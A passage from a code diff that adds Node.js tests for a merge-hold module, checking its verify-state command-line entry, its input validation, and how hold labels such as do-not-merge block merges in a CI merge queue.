+    assert.equal(holdsModule.verifyHold(headStatus([state, "#41: pr-verify FAIL on this head"]), 41, HEAD), holdsModule.verifyNotPassedLine(41, HEAD, state));
+  }
+});
+
+test("the verify-state entry prints verifyState over the combined status file it is given, and exits non-zero on a bad input", () => {
+  const dir = tempDir("verify-state-");
+  const cli = (number, input) => {
+    const file = join(dir, "status.json");
+    writeFileSync(file, input);
+    return spawnSync(process.execPath, [new URL("./merge-holds.mjs", import.meta.url).pathname, "verify-state", ...(number === undefined ? [] : [number, file])], { input: "", encoding: "utf8" });
+  };
+  const passed = cli("41", JSON.stringify(headStatus(["success", "#41: pr-verify PASS on this head"])));
+  assert.deepEqual([passed.status, passed.stdout], [0, "success\n"], passed.stderr);
+  assert.deepEqual([cli("41", JSON.stringify(headStatus())).status, cli("41", JSON.stringify(headStatus())).stdout], [0, "\n"], "none prints an empty line");
+  for (const [label, number, input] of [
+    ["a list cut short", "41", JSON.stringify({ ...headStatus(), total_count: 9 })],
+    ["input that is not JSON", "41", "{"],
+    ["a number that is not a pull request number", "041", JSON.stringify(headStatus())],
+    ["no number", undefined, JSON.stringify(headStatus())],
+  ]) {
+    const run = cli(number, input);
+    assert.notEqual(run.status, 0, label);
+    assert.equal(run.stdout, "", label);
+  }
+  const missing = spawnSync(process.execPath, [new URL("./merge-holds.mjs", import.meta.url).pathname, "verify-state", "41"], { input: JSON.stringify(headStatus()), encoding: "utf8" });
+  assert.notEqual(missing.status, 0, "no status file, even with the status on stdin");
+});
+
+test("every verify-state and verify_hold call passes the combined status as a file, never on stdin", () => {
+  const root = new URL("../../../", import.meta.url);
+  const calls = [".github/scripts/pr-dispatch-feedback/rerun-ci-status.sh"].flatMap((path) =>
+    readFileSync(new URL(path, root), "utf8")
+      .split("\n")
+      .filter((line) => /merge-holds\.mjs" verify-state|merge-holds\.mjs verify-state|\bverify_hold "/.test(line))
+      .map((line) => [path, line.trim()]),
+  );
+  assert.equal(calls.length, 1, JSON.stringify(calls));
+  for (const [path, line] of calls) {
+    assert.match(line, /(verify-state|verify_hold) ("[^"]+" ){1,2}"[^"]*status[^"]*"/, `${path}: ${line}`);
+    assert.doesNotMatch(line, /\|\s*node|<<</, `${path}: ${line}`);
+  }
+});
+
+test("verify-state reads its status file while stdin is a non-blocking pipe whose writer has not written yet", async () => {
+  const dir = tempDir("verify-state-race-");
+  const file = join(dir, "status.json");
+  writeFileSync(file, JSON.stringify(headStatus(["success", "#41: pr-verify PASS on this head"])));
+  const run = await runWithLateNonBlockingStdin(new URL("./merge-holds.mjs", import.meta.url).pathname, ["verify-state", "41", file], dir);
+  assert.deepEqual([run.status, run.stdout], [0, "success\n"], run.stderr);
+});
+
+test("labelHolds holds a hold label whatever its case, as the arm and the guard do", () => {
+  const tracker = { config: { role_labels: { "human-gated": "needs-human" } } };
+  const caps = (name) => name.replace(/(^|[ -])[a-z]/g, (letter) => letter.toUpperCase());
+  for (const name of [...holdsModule.MERGE_HOLD_LABELS, "needs-human"]) {
+    for (const label of [name.toUpperCase(), caps(name), { name: caps(name) }]) {
+      const reasons = holdsModule.labelHolds([label], tracker, 7);
+      assert.equal(reasons.length, 1, `${JSON.stringify(label)} holds`);
+      assert.ok(reasons[0].startsWith(`#7 carries `) && reasons[0].includes(`'${name}'`), reasons[0]);
+    }
+  }
+  assert.deepEqual(holdsModule.labelHolds(["Do-Not-Merge-Later", { name: null }, {}], tracker, 7), []);
+  assert.deepEqual(holdsModule.heldLabels([{ name: "PR-Verify-Failed" }, "DO-NOT-MERGE"], holdsModule.MERGE_HOLD_LABELS), ["do-not-merge", "pr-verify-failed"]);
+});
+
+test("labelHolds adds the tracker binding's merge_hold_labels to the built-in three, which no binding removes", () => {
+  const tracker = { config: { merge_hold_labels: ["  On Hold ", "do-not-merge", "", 7] } };
+  assert.deepEqual(holdsModule.mergeHoldLabels(tracker), [...holdsModule.MERGE_HOLD_LABELS, "On Hold"]);
+  assert.deepEqual(holdsModule.mergeHoldLabels({ config: { merge_hold_labels: [] } }), [...holdsModule.MERGE_HOLD_LABELS]);
+  assert.deepEqual(holdsModule.mergeHoldLabels(null), [...holdsModule.MERGE_HOLD_LABELS]);
+  assert.deepEqual(holdsModule.labelHolds([{ name: "on hold" }], tracker, 7), [
+    "#7 carries 'On Hold', a hold label of the tracker binding (config.merge_hold_labels); the merge queue removes it. Remove the label and re-queue to merge.",
+  ]);
+  assert.equal(holdsModule.labelHolds([{ name: "do-not-merge" }], { config: { merge_hold_labels: ["other"] } }, 7).length, 1, "a binding that lists other labels still holds do-not-merge");
+  assert.deepEqual(holdsModule.labelHolds([{ name: "on hold" }], null, 7), [], "no binding, no extra label");
+});
+
+test("this repository's tracker binding lists the built-in merge hold labels", () => {
+  const binding = JSON.parse(holdsModule.trackerBindingText(new URL("../../../docs/conventions/work-items.yaml", import.meta.url).pathname));
+  assert.deepEqual(binding.config.merge_hold_labels, [...holdsModule.MERGE_HOLD_LABELS]);
 });
